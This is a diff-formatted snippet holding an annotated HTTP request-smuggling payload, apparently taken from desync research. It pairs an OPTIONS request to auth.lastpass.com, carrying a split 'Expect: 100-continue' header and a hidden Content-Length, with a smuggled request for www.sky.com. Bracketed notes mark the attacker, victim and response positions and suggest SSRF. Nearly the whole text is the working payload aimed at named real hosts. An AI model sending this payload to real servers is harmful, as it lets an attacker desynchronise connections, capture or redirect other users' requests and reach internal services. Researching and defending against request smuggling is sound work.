@@ -1,0 +1,12 @@
+{[!!!attacker!!!]OPTIONS /anything HTTP/1.1
+Host: auth.lastpass.com
+Expect:
+ 100-continue[!!!visible partiall - bad implementation!!!]
+Content-Length: 39[!!!hidden - assume expect reqs have no body!!!]
+
+}[!!!response 1 here!!!]{[!!!attacker!!!]GET / HTTP/1.1
+Host: www.sky.com
+X: y[!!!victim!!!]GET /anything HTTP/1.1
+Host: auth.lastpass.com
+
+}[!!!probably SSRF!!!][!!!response 2 from sky.com here!!!]{
